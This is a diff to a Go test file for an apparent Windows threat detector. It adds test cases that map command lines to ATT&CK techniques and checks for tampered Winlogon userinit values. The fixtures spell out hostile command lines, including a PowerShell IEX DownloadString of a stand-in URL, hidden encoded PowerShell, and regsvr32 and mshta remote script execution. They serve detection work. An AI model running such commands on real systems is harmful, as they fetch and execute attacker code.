@@ -73,6 +73,8 @@ func TestClassifyCommand(t *testing.T) {
 		{`powershell.exe -NoP -w hidden -enc SQBFAFgA`, "T1059.001"},
 		{`pwsh -EncodedCommand ZQBjAGgAbwA=`, "T1059.001"},
 		{`powershell -c "IEX (New-Object Net.WebClient).DownloadString('http://x')"`, "T1059.001"},
+		{`powershell /en ZQBjAGgAbwA=`, "T1059.001"},
+		{`powershell /w hidden -File x.ps1`, "T1059.001"},
 		{`mshta.exe vbscript:Execute("x")`, "T1218.005"},
 		{`regsvr32 /s /n /u /i:http://x/a.sct scrobj.dll`, "T1218.010"},
 		{`rundll32.exe javascript:"\..\mshtml,RunHTMLApplication"`, "T1218.011"},
@@ -134,6 +136,22 @@ func TestWinlogon(t *testing.T) {
 	}})
 	if len(dirty.f) != 2 || dirty.f[0].Evidence["unexpected"] != `C:\ProgramData\x.exe` {
 		t.Errorf("modified Winlogon not detected: %+v", dirty.f)
+	}
+}
+
+func TestUnexpectedEntries(t *testing.T) {
+	for value, want := range map[string]int{
+		`userinit.exe`:                           0,
+		`C:\Windows\system32\userinit.exe,`:      0,
+		`%SystemRoot%\System32\userinit.exe`:     0,
+		`D:\WINNT\system32\userinit.exe`:         0,
+		`C:\Users\Public\userinit.exe`:           1,
+		`C:\Windows\Temp\userinit.exe`:           1,
+		`C:\Windows\system32\userinit.exe,x.exe`: 1,
+	} {
+		if got := unexpectedEntries(value, "userinit.exe"); len(got) != want {
+			t.Errorf("unexpectedEntries(%q) = %v, want %d", value, got, want)
+		}
 	}
 }
 
